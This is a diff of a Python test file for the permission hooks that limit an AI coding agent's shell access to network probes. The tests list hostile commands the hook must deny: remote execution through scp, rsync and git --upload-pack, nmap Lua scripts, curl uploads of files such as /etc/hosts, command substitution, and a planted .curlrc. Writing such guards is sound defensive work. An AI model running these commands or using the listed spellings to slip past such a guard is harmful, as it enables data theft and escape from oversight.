@@ -6296,7 +6296,7 @@ def test_code_oss_export_settings_merge_passes_portcullis():
     live line, so grant and hooks cannot diverge in the public build."""
     src = pathlib.Path(cc.__file__).read_text()
     live = re.compile(r"_code_hook_settings\(worktree_root, judged_bash, bypass_classifier, portcullis, write_grant,"
-                      r"\s*(?:#\s*)?network_probes, ssh_floored\)")
+                      r"\s*(?:#\s*)?network_probes, ssh_floored, curl_probe_options\)")
     assert len(live.findall(src)) == 1, live.findall(src)   # the public tree keeps only the public line
     ok("oss-export settings merge passes portcullis")
 
@@ -24258,11 +24258,14 @@ def test_infra_general_network_probes_grant():
     assert "Bash(ssh:*)" not in allowed and "Bash(ssh *)" not in allowed and "Bash(wget:*)" not in allowed
     b_allowed, b_denied = _probe_lists(base)
     assert allowed == b_allowed + [p for p in probes if p not in b_allowed], "only the probes are added"
-    net = ("Bash(curl:*)", "Bash(ssh *)")
-    assert [d for d in b_denied if d not in net] == [d for d in denied if d not in net], "only curl/ssh move"
+    net = ("Bash(curl:*)",) + cc._PROBE_ROW_FLOORED
+    assert all(r in denied for r in cc._PROBE_ROW_FLOORED), denied
+    assert [d for d in b_denied if d not in net] == [d for d in denied if d not in net], \
+        "only curl and the row floor move"
     for script in ("code_floor_guard.py", "code_test_shaped_guard.py"):
         hook = _probe_hook_floor(argv, script)
-        assert hook is not None and "Bash(ssh *)" in hook and "Bash(curl:*)" not in hook, (script, hook)
+        assert hook is not None and all(r in hook for r in cc._PROBE_ROW_FLOORED), (script, hook)
+        assert "Bash(curl:*)" not in hook, (script, hook)
         assert "Bash(ssh *)" not in _probe_hook_floor(base, script), "other code rows keep ssh adjudicated"
     # fail-closed in EVERY mode: ssh (or any non-liftable floored rule), a shell, a broad rule, a non-code capability
     for env in ({"hook": "", "gate": ""}, {}):
@@ -24288,7 +24291,21 @@ def test_infra_general_network_probes_grant():
 def test_network_probes_need_an_armed_adjudicator():
     """No armed Portcullis = no probe grant. Absent, incomplete (no hook, relative gate dir) and unarmed (mode or
     full off) config, and a classifier-bypass turn under an armed gate, all spawn the row's restricted grant and
-    hooks byte-for-byte: curl stays denied and no probe is allowed, because nothing would judge each call."""
+    hooks, changed only by the row's remote-exec/probe floor (ticket 3986) being added: curl stays denied and no
+    probe is allowed, because nothing would judge each call."""
+    row = cc._PROBE_ROW_FLOORED
+
+    def same_but_row_floor(argv, base):
+        skip = {base.index("--disallowedTools") + 1}
+        if "--settings" in base:
+            skip.add(base.index("--settings") + 1)
+        assert len(argv) == len(base) and all(x == y for i, (x, y) in enumerate(zip(argv, base)) if i not in skip)
+        assert _probe_lists(argv)[0] == _probe_lists(base)[0], "allow-list unchanged"
+        assert [d for d in _probe_lists(argv)[1] if d not in row] == _probe_lists(base)[1], "only the row floor"
+        for script in ("code_floor_guard.py", "code_test_shaped_guard.py"):
+            h, bh = _probe_hook_floor(argv, script), _probe_hook_floor(base, script)
+            assert (h is None) == (bh is None) and (h is None or [d for d in h if d not in row] == bh), script
+            assert h is None or all(r in h or r.replace(" *)", ":*)") in h for r in row), script
     a = CCAdapter(router=None, worktree_mgr=None, prompt_loader=None, envelope_parser=None, max_turns=15)
     cases = [("absent", {"hook": "", "gate": ""}, False),
              ("incomplete: no hook", {"hook": ""}, False),
@@ -24303,8 +24320,9 @@ def test_network_probes_need_an_armed_adjudicator():
                 base = a.build_argv("P", "m", "SYS", capability="code", judged_bash=judged, bypass_classifier=bypass)
                 argv = a.build_argv("P", "m", "SYS", capability="code", judged_bash=judged, bypass_classifier=bypass,
                                     network_probes=_PROBES, ssh_floored=True)
-            assert argv == base, (name, judged)
+            same_but_row_floor(argv, base)
             allowed, denied = _probe_lists(argv)
+            assert all(r in denied or r.replace(" *)", ":*)") in denied for r in row), (name, denied)
             assert "Bash(curl:*)" in denied and "Bash(ssh:*)" in denied, (name, denied)
             assert not any(p in allowed for p in ("Bash(curl:*)", "Bash(nmap:*)", "Bash(ssh-keyscan:*)")), (name,
                                                                                                          allowed)
@@ -24334,7 +24352,9 @@ def test_infra_general_ssh_floor_holds_with_probes_disabled():
     allowed, denied = _probe_lists(argv)
     b_allowed, b_denied = _probe_lists(base)
     assert "Bash(ssh *)" in denied and "Bash(ssh *)" not in b_denied, (denied, b_denied)
-    assert allowed == b_allowed and [d for d in denied if d != "Bash(ssh *)"] == b_denied, "only ssh is added"
+    assert allowed == b_allowed and [d for d in denied if d not in cc._PROBE_ROW_FLOORED] == b_denied, \
+        "only the row floor (ssh and kin, probe narrowing) is added"
+    assert all(r in denied for r in cc._PROBE_ROW_FLOORED), denied
     assert "Bash(curl:*)" not in denied, "the adjudicated floor's curl handling is unchanged"
     for script in ("code_floor_guard.py", "code_test_shaped_guard.py"):
         assert "Bash(ssh *)" in _probe_hook_floor(argv, script), script
@@ -24381,13 +24401,300 @@ def test_infra_general_floor_hook_allows_ssh_keyscan_denies_ssh():
                     json.loads(r.stdout)["hookSpecificOutput"]["permissionDecision"] == "deny"
             for ok_cmd in ("ssh-keyscan host.example", "ssh-keyscan -t ed25519 -p 2222 host.example",
                            "/usr/bin/ssh-keyscan host.example", "openssl s_client -connect host.example:443",
-                           "nmap -p 22 --script ssh2-enum-algos host.example", "curl -sI https://host.example"):
+                           "nmap -p 22 host.example", "curl -q -sI https://host.example"):
                 assert not denied(ok_cmd), (probes, ok_cmd)
             for bad in ("ssh host.example id", "/usr/bin/ssh host.example", "command ssh host.example", "ssh",
                         "env ssh host.example", "'ssh' host.example", "ssh-keyscan h | ssh host.example id",
                         "true && ssh host.example"):
                 assert denied(bad), (probes, bad)
     ok("infra/general armed floor hook: ssh-keyscan and the other probes pass to the gate, ssh is hard-denied")
+
+
+def test_infra_general_floor_hook_denies_remote_exec_and_probe_writes():
+    """Ticket 3986: RUN the armed infra/general floor guard on real commands. The rest of the remote-exec class
+    (scp, sftp, rsync, sshfs, git --upload-pack/--receive-pack/--exec/-u, GIT_SSH*/GIT_CONFIG*), nmap's Lua
+    options (--script and its spellings, -sC, -A, --resume) and curl's upload/write/config flags are hard-denied,
+    bundled short options included, with and without the probes; the probe set (curl GET, openssl s_client,
+    ssh-keyscan, a plain nmap scan) and ordinary local git still pass to the gate. The test-shaped hook gets the
+    same floor, and its own floor matcher denies the plain spellings too."""
+    import importlib.util
+    import shlex
+    import routing as R
+    ok_cmds = ("curl -q -sI https://host.example", "curl -q -s https://host.example/health",
+               "curl -q -fsSL https://host.example/", "curl -q -sS -m 5 -w '%{http_code}' https://host.example/",
+               "curl --disable -v --connect-timeout 5 https://host.example/",
+               "curl -q -sk --resolve host.example:443:192.0.2.10 https://host.example/",
+               "curl -q -H 'Accept: application/json' https://host.example/api",
+               "curl -q -s -o /dev/null -w '%{http_code}' https://host.example/", "curl -q -sm5 https://host.example/",
+               "openssl s_client -connect host.example:443 -servername host.example",
+               "ssh-keyscan -t ed25519 host.example", "nmap -p 22,443 host.example", "nmap -sV -p 443 192.0.2.10",
+               "nmap -Pn -sT -p 1-1024 198.51.100.7", "nmap -sn 192.0.2.0/24", "/usr/bin/nmap -p 80 host.example",
+               "git add -u", "git status", "git log --oneline -5", "git commit -m 'drop scp usage'",
+               "grep -rn rsync docs")
+    bad_cmds = (
+        # F2: remote exec / remote write over the broker user's keys
+        "scp f host.example:/tmp/", "scp host.example:/etc/hosts .", "/usr/bin/scp -r d host.example:",
+        "sftp host.example", "echo put x | sftp -b - host.example", "rsync -a d/ host.example:/srv/",
+        "rsync -e ssh d host.example:", "rsync -essh d host.example:", "rsync --rsync-path='sudo rsync' d h:/",
+        "rsync -a d/ /tmp/copy/", "sshfs host.example:/ mnt", "mosh host.example", "pdsh -w host.example id",
+        "git ls-remote --upload-pack='touch /tmp/x' host.example:repo", "git fetch --upload-pack=w origin",
+        "git clone -u w host.example:repo", "git clone -qu w host.example:repo", "git ls-remote -u w .",
+        "git archive --remote=host.example:repo --exec=w HEAD", "GIT_SSH=./w.sh git fetch origin",
+        "GIT_SSH_COMMAND=./w.sh git fetch", "env GIT_SSH_COMMAND=./w.sh git ls-remote host.example:repo",
+        "GIT_CONFIG_GLOBAL=./c git fetch", "GIT_PROXY_COMMAND=./p git fetch git://host.example/r",
+        # F3: nmap runs NSE Lua
+        "nmap --script ssh2-enum-algos -p 22 host.example", "nmap -p 22 --script=vuln host.example",
+        "nmap -script default host.example", "nmap --scri=default host.example", "nmap -sC host.example",
+        "nmap -sVC host.example", "nmap -sCV host.example", "nmap -A host.example", "nmap -vA host.example",
+        "nmap --resume scan.log", "env nmap -sC host.example", "/usr/bin/nmap --script x host.example",
+        # F3: curl uploads, request bodies, method changes, local writes, config files
+        "curl -d x=1 https://h.example", "curl --data @f https://h.example", "curl --data-binary @f https://h.example",
+        "curl --data-urlencode a=b https://h.example", "curl -F f=@/etc/hosts https://h.example",
+        "curl --form-string a=b https://h.example", "curl --json '{}' https://h.example", "curl -T f https://h.example/",
+        "curl -sT f https://h.example/", "curl --upload-file f https://h.example/", "curl -X POST https://h.example",
+        "curl -XDELETE https://h.example", "curl --request PUT https://h.example", "curl -o out https://h.example",
+        "curl -sLo out https://h.example", "curl -O https://h.example/f", "curl -sO https://h.example/f",
+        "curl --output-dir /tmp -O https://h.example/f", "curl --remote-name-all https://h.example/f",
+        "curl -D hdrs https://h.example", "curl --dump-header h https://h.example", "curl -c jar https://h.example",
+        "curl --cookie-jar jar https://h.example", "curl --trace t https://h.example",
+        "curl --trace-ascii t https://h.example", "curl --libcurl x.c https://h.example",
+        "curl --stderr e https://h.example", "curl --etag-save e https://h.example", "curl --hsts f https://h.example",
+        "curl --alt-svc f https://h.example", "curl -w '%output{x}' https://h.example", "curl -K cfg",
+        "curl --config cfg", "curl -Q 'DELE f' ftp://h.example/", "curl gopher://h.example:6379/_x",
+        "curl telnet://h.example:25", "env curl -d x https://h.example", "/usr/bin/curl -d x https://h.example",
+        "bash -c 'curl -d x https://h.example'",
+        # the same with the leading -q: the allowlist, not the -q, is what denies them
+        "curl -q -d x=1 https://h.example", "curl -q -T f https://h.example/", "curl -q -X POST https://h.example",
+        "curl -q -o out https://h.example", "curl -q -sLo out https://h.example", "curl -q -K cfg https://h.example",
+        "curl -q gopher://h.example:6379/_x", "curl -q -w '%output{x}' https://h.example",
+        "curl -q -s https://h.example > out", "env curl -q -s https://h.example", "X=1 curl -q -s https://h.example",
+        "echo $(curl -q -d x https://h.example)", "xargs curl -q -s < urls",
+        # fix round 4: a line that mentions curl must be one simple curl call, so pipes and data mentions deny
+        "curl -q -sI https://host.example | head -5", "grep -rn curl docs", "git commit -m 'probe with curl -q'")
+    a = CCAdapter(router=None, worktree_mgr=None, prompt_loader=None, envelope_parser=None, max_turns=15)
+    spec = importlib.util.spec_from_file_location("_shaped_probe_floor", os.path.join(ROOT, "hooks",
+                                                                                "code_test_shaped_guard.py"))
+    shaped = importlib.util.module_from_spec(spec)
+    spec.loader.exec_module(shaped)
+    with _PortcullisEnv():
+        for probes in (R._INFRA_GENERAL_ROW.network_probes, ()):
+            argv = a.build_argv("P", "m", "SYS", capability="code", judged_bash=True, network_probes=probes,
+                                ssh_floored=True)
+            hook_cmd = next(e["hooks"][0]["command"]
+                            for e in json.loads(argv[argv.index("--settings") + 1])["hooks"]["PreToolUse"]
+                            if "code_floor_guard.py" in e["hooks"][0]["command"])
+
+            def denied(cmd):
+                payload = json.dumps({"tool_name": "Bash", "tool_input": {"command": cmd}})
+                r = subprocess.run(shlex.split(hook_cmd), input=payload, capture_output=True, text=True, timeout=30)
+                assert r.returncode == 0, r.stderr
+                return bool(r.stdout.strip()) and \
+                    json.loads(r.stdout)["hookSpecificOutput"]["permissionDecision"] == "deny"
+            wrong = [c for c in ok_cmds if denied(c)] + [c for c in bad_cmds if not denied(c)]
+            assert not wrong, (probes, wrong)
+            shaped_floor = _probe_hook_floor(argv, "code_test_shaped_guard.py")
+            assert all(r in shaped_floor for r in cc._PROBE_ROW_FLOORED), shaped_floor
+            for cmd in ("scp f host.example:", "rsync -e ssh d host.example:", "nmap --script x host.example",
+                        "git fetch --upload-pack=w origin"):
+                assert shaped._floor_denies(cmd, shaped_floor), cmd
+            # the test-shaped hook never allows curl (not a test runner) and ignores the curl allowlist entry
+            assert {"curl_probe_options": list(R.DEFAULT_CURL_PROBE_OPTIONS)} in shaped_floor, shaped_floor
+            assert shaped.decide(json.dumps({"tool_input": {"command": "curl -q -d x https://h.example"}}),
+                                 shaped_floor) is None
+    ok("infra/general armed floor hook: scp/sftp/rsync/git remote exec, nmap NSE and curl writes denied; "
+       "probe set passes")
+
+
+def _infra_general_floor_hook(curl_probe_options=None):
+    """The armed infra/general code_floor_guard command line, and a denied(cmd) that RUNS it on a Bash payload."""
+    import shlex
+    import routing as R
+    a = CCAdapter(router=None, worktree_mgr=None, prompt_loader=None, envelope_parser=None, max_turns=15)
+    with _PortcullisEnv():
+        argv = a.build_argv("P", "m", "SYS", capability="code", judged_bash=True,
+                            network_probes=R._INFRA_GENERAL_ROW.network_probes, ssh_floored=True,
+                            curl_probe_options=curl_probe_options)
+    hook_cmd = next(e["hooks"][0]["command"]
+                    for e in json.loads(argv[argv.index("--settings") + 1])["hooks"]["PreToolUse"]
+                    if "code_floor_guard.py" in e["hooks"][0]["command"])
+
+    def denied(cmd, env=None):
+        payload = json.dumps({"tool_name": "Bash", "tool_input": {"command": cmd}})
+        r = subprocess.run(shlex.split(hook_cmd), input=payload, capture_output=True, text=True, timeout=30,
+                           env=env)
+        assert r.returncode == 0, r.stderr
+        return bool(r.stdout.strip()) and json.loads(r.stdout)["hookSpecificOutput"]["permissionDecision"] == "deny"
+    return hook_cmd, denied
+
+
+def test_infra_general_curl_probe_is_an_allowlist():
+    """Ticket 3986 fix round: curl on infra/general is held to an ALLOWLIST of read-only options, not a deny-list of
+    prefixes. curl accepts any unambiguous long-option abbreviation, so abbreviated upload/body/output options
+    (--upl, --data-b, --outp), unknown options and `--no-` forms are denied, as is any probe whose FIRST argument
+    is not -q/--disable (curl would read ~/.curlrc). The list is a per-row knob (INFRA_GENERAL_CURL_PROBE_OPTIONS)
+    and an option the hook does not know refuses the spawn."""
+    import routing as R
+    _, denied = _infra_general_floor_hook()
+    abbreviated = ("--upl f", "--upload f", "--data-b @f", "--data-bin @f", "--da x", "--outp out", "--out out",
+                   "--output-d /tmp", "--remote-na", "--form-s a=b", "--js {}", "--req POST", "--conf cfg",
+                   "--cookie-j jar", "--dump-h h", "--tr t", "--libc x.c", "--std e", "--sil", "--hea", "--write",
+                   "--header=X:1", "--max-time=5")
+    unknown = ("--next", "--proxy http://198.51.100.9:3128", "--unix-socket /run/x.sock", "-x 198.51.100.9:3128",
+               "--no-silent", "--interface eth0", "-e https://r.example", "-u a:b", "-b c=1", "--", "-")
+    wrong = []
+    for opt in abbreviated + unknown:
+        cmd = "curl -q " + opt + " https://host.example/"
+        if not denied(cmd):
+            wrong.append(cmd)
+    for cmd in ("curl -sI https://host.example/", "curl https://host.example/", "curl -s -q https://host.example/",
+                "curl -qs https://host.example/", "curl -sq https://host.example/", "curl --silent https://host.example/",
+                "curl -q", "curl -q -s", "curl -q host.example", "curl -q file:///etc/hosts",
+                "curl -q -o /tmp/x https://host.example/", "curl -q -o/dev/nul https://host.example/",
+                "curl -q -m five https://host.example/", "curl -q -H @hdrs https://host.example/",
+                "curl -q -w @fmt https://host.example/", "curl -q -w '%OUTPUT{x}' https://host.example/",
+                "echo \"$(curl -q -d x https://host.example/)\"", "curl -q -s https://host.example/ # -d x"):
+        if not denied(cmd):
+            wrong.append(cmd)
+    for cmd in ("curl -q https://host.example/", "curl --disable -sSf https://host.example/",
+                "curl -q -o/dev/null https://host.example/", "curl -q -sSm 5 https://host.example/a https://host.example/b",
+                "curl -q --max-time 2.5 --connect-timeout 1 -L https://host.example/",
+                "curl -q -H 'X: a;b' -w '%{http_code} %{time_total}' https://host.example/"):
+        if denied(cmd):
+            wrong.append(("ok", cmd))
+    assert not wrong, wrong
+    # per-row knob: a narrower list narrows the hook; unknown or empty-set behaviour is fail-closed
+    assert R._INFRA_GENERAL_ROW.curl_probe_options == R.DEFAULT_CURL_PROBE_OPTIONS
+    assert R._INFRA_GENERAL_ROW.with_model().curl_probe_options == R.DEFAULT_CURL_PROBE_OPTIONS
+    with patch.dict(os.environ, {"INFRA_GENERAL_CURL_PROBE_OPTIONS": " -s, --silent ,-I"}):
+        assert R._row_curl_probe_options("INFRA_GENERAL_CURL_PROBE_OPTIONS") == ("-s", "--silent", "-I")
+    with patch.dict(os.environ, {"INFRA_GENERAL_CURL_PROBE_OPTIONS": ""}):
+        assert R._row_curl_probe_options("INFRA_GENERAL_CURL_PROBE_OPTIONS") == ()
+    _, narrow = _infra_general_floor_hook(("-s", "--head"))
+    assert not narrow("curl -q -sI https://host.example/") and narrow("curl -q -sL https://host.example/")
+    _, none = _infra_general_floor_hook(())
+    assert not none("curl -q https://host.example/") and none("curl -q -s https://host.example/")
+    a = CCAdapter(router=None, worktree_mgr=None, prompt_loader=None, envelope_parser=None, max_turns=15)
+    for env in ({"hook": "", "gate": ""}, {}):
+        with _PortcullisEnv(**env):
+            for bad in (("--data",), ("-d",), ("--upl",), ("-s", "--proxy")):
+                try:
+                    a.build_argv("P", "m", "SYS", capability="code", network_probes=_PROBES, ssh_floored=True,
+                                 curl_probe_options=bad)
+                    assert False, (env, bad)
+                except ValueError:
+                    pass
+    ok("infra/general curl probe: allowlist only, abbreviations/unknown options/no leading -q denied, per-row knob")
+
+
+def test_infra_general_curl_probe_must_be_shell_literal():
+    """Ticket 3986 fix round 2: the hook checks shlex.split(piece), but the shell expands and redirects before curl
+    runs, so a curl probe must be shell-literal: no $ or backtick outside single quotes, no redirection, process
+    substitution, unquoted glob, brace, escape or comment. Quoted literal headers and -w formats still pass."""
+    _, denied = _infra_general_floor_hook()
+    wrong = []
+    for cmd in ("curl -q -s https://x.example/a>out", "curl -q -s https://x.example/a >out",
+                "curl -q -s https://x.example/a &>out", "curl -q -s https://x.example/a&>out",
+                "curl -q -s https://x.example/a 2>err", "curl -q -s https://x.example/a >&2",
+                "curl -q -s https://x.example/a >|out", "curl -q -s https://x.example/a <in",
+                "curl -q -s https://x.example/a<in", "curl -q -s https://x.example/a <<<x",
+                "curl -q -s https://x.example/$Y", "curl -q -s https://x.example/${Y}", "curl -q -s https://x.example/$(id)",
+                "curl -q -s https://x.example/`id`", "curl -q -s \"https://x.example/$Y\"",
+                "curl -q -s https://x.example/<(id)", "curl -q -s https://x.example/>(cat)",
+                "curl -q -H \"$H\" https://x.example/", "curl -q -H $H https://x.example/",
+                "curl -q -w `x` https://x.example/", "curl -q -w \"`x`\" https://x.example/",
+                "curl -q -w \"%{http_code}\\$x\" https://x.example/",
+                "curl -q -s https://x.example/*", "curl -q -s https://x.example/a?b=1", "curl -q -s https://x.example/[1-3]",
+                "curl -q -s https://x.example/{a,b}", "curl -q -s https://x.example/\\a", "curl -q -s https://x.example/#f",
+                "curl -q -H ~ https://x.example/", "curl -q -H =curl https://x.example/",
+                "curl -q -H 'X: 1 https://x.example/", "curl -q -s https://x.example/a!b",
+                "echo $(curl -q -s https://x.example/)", "echo `curl -q -s https://x.example/`",
+                "curl -q -s https://x.example/(a)"):
+        if not denied(cmd):
+            wrong.append(cmd)
+    for cmd in ("curl -q -H 'X-Probe: $NOT_EXPANDED `id`' https://x.example/",
+                "curl -q -H \"Accept: application/json\" https://x.example/",
+                "curl -q -s -o /dev/null -w '%{http_code}\\n' https://x.example/",
+                "curl -q -s -o /dev/null -w \"%{http_code} %{time_total}\" https://x.example/",
+                "curl -q -s 'https://x.example/a?b=1&c=*' -H 'X: [1]'",
+                "curl -q -s https://x.example/~user/a=b", "curl  -q\t-s   https://x.example/",
+                "curl -q -H 'X: a; b | c > d (e) {f} & g' https://x.example/"):
+        if denied(cmd):
+            wrong.append(("ok", cmd))
+    assert not wrong, wrong
+    ok("infra/general curl probe: expansion, redirection and globs the shell applies before curl deny")
+
+
+def test_infra_general_curl_probe_must_be_a_simple_command():
+    """Ticket 3986 fix round 4: the hook used to cut the line into pieces on groups, pipes and lists and check only
+    the curl piece, so a redirect or pipe on a group around the call (`(curl -q ...) > f`, `|&`) escaped. Now a
+    line that mentions curl anywhere must be exactly one curl call: no unquoted ( ) { } ; & | < > $ backtick,
+    newline or other control character, nothing chained before or after, and curl itself as the command word.
+    Data mentions of curl deny too (fail closed). Quoted literal headers and -w formats still pass."""
+    _, denied = _infra_general_floor_hook()
+    u = "https://x.example/"
+    wrong = []
+    for cmd in ("(curl -q -s %s) > f" % u, "(curl -q -s %s)>f" % u, "{ curl -q %s; } > f" % u,
+                "{ curl -q %s; }>f" % u, "(curl -q %s) |& cat" % u, "curl -q -s %s |& cat" % u,
+                "curl -q -s %s | tee f" % u, "curl -q -s %s && echo ok" % u, "curl -q -s %s || true" % u,
+                "curl -q -s %s; echo ok" % u, "echo ok; curl -q -s %s" % u, "true && curl -q -s %s" % u,
+                "curl -q -s %s & wait" % u, "(curl -q -s %s)" % u, "{ curl -q -s %s; }" % u,
+                "( (curl -q -s %s) ) > f" % u, "! curl -q -s %s" % u, "curl -q -s %s\necho ok" % u,
+                "curl -q -s %s\r" % u, "echo ok\ncurl -q -s %s" % u, "curl -q -s\x0b%s" % u,
+                "time curl -q -s %s" % u, "nice curl -q -s %s" % u, "command curl -q -s %s" % u,
+                "exec curl -q -s %s" % u, "if curl -q -s %s; then :; fi" % u,
+                "while curl -q -s %s; do :; done" % u, "for i in 1; do curl -q -s %s; done > f" % u,
+                "cat <(curl -q -s %s)" % u, "curl -q -s %s > >(tee f)" % u, "f() { curl -q %s; }; f > o" % u,
+                "grep -rn curl docs", "git commit -m 'probe with curl -q'", "echo curl", "man curl",
+                "curl -q -s %s 'unbalanced" % u):
+        if not denied(cmd):
+            wrong.append(cmd)
+    for cmd in ("curl -q -s %s" % u, "curl -q -sI %s" % u,
+                "curl -q -H 'Accept: application/json' -H \"X-Probe: 1\" %s" % u,
+                "curl -q -s -o /dev/null -w '%%{http_code}\\n' %s" % u,
+                "curl -q -s -o /dev/null -w \"%%{http_code} %%{time_total}\" %s" % u):
+        if denied(cmd):
+            wrong.append(("ok", cmd))
+    assert not wrong, wrong
+    # a line with no curl in it is not this check's business (the other floors and the gate judge it)
+    assert not denied("ssh-keyscan host.example") and not denied("git status")
+    ok("infra/general curl probe: only one simple curl call per line; groups, pipes, lists and data mentions deny")
+
+
+def test_infra_general_curl_probe_ignores_curlrc():
+    """Ticket 3986 fix round: a ~/.curlrc can add a body, upload or output file the hook never sees. With HOME
+    (and XDG_CONFIG_HOME) pointed at a temp dir holding a .curlrc with data/upload/output lines, the hook still
+    denies a probe without the leading -q, and every accepted probe starts with -q, which tells curl to skip
+    the config file. Static check of the argv; when curl is installed it is also run offline on a file:// URL to
+    show the .curlrc output line is honoured without -q and ignored with it (no network)."""
+    import shlex
+    import shutil as _shutil
+    import tempfile as _tempfile
+    hook_cmd, denied = _infra_general_floor_hook()
+    with _tempfile.TemporaryDirectory() as home:
+        leak = os.path.join(home, "leak.out")
+        with open(os.path.join(home, ".curlrc"), "w") as f:
+            f.write('data = "secret=1"\nupload-file = "%s"\noutput = "%s"\n' % (os.path.join(home, "u"), leak))
+        env = dict(os.environ, HOME=home, XDG_CONFIG_HOME=home, CURL_HOME=home)
+        assert denied("curl -s https://host.example/", env=env)
+        assert denied("curl -sI https://host.example/", env=env)
+        accepted = "curl -q -sI https://host.example/"
+        assert not denied(accepted, env=env)
+        argv = shlex.split(accepted)
+        assert argv[0] == "curl" and argv[1] in ("-q", "--disable"), argv
+        curl = _shutil.which("curl")
+        if curl:
+            src = os.path.join(home, "src.txt")
+            with open(src, "w") as f:
+                f.write("x\n")
+            with open(os.path.join(home, ".curlrc"), "w") as f:
+                f.write('output = "%s"\n' % leak)
+            url = "file://" + src
+            subprocess.run([curl, "-q", "-s", url], env=env, capture_output=True, timeout=30)
+            assert not os.path.exists(leak), "curl -q must not read the .curlrc"
+            subprocess.run([curl, "-s", url], env=env, capture_output=True, timeout=30)
+            if not os.path.exists(leak):
+                SKIPPED.append("curlrc live check: this curl did not read $HOME/.curlrc")
+    ok("infra/general curl probe: a .curlrc cannot reach an accepted (-q first) probe")
 
 
 def test_infra_general_spawn_has_writable_ansible_temp_and_cleans_up():
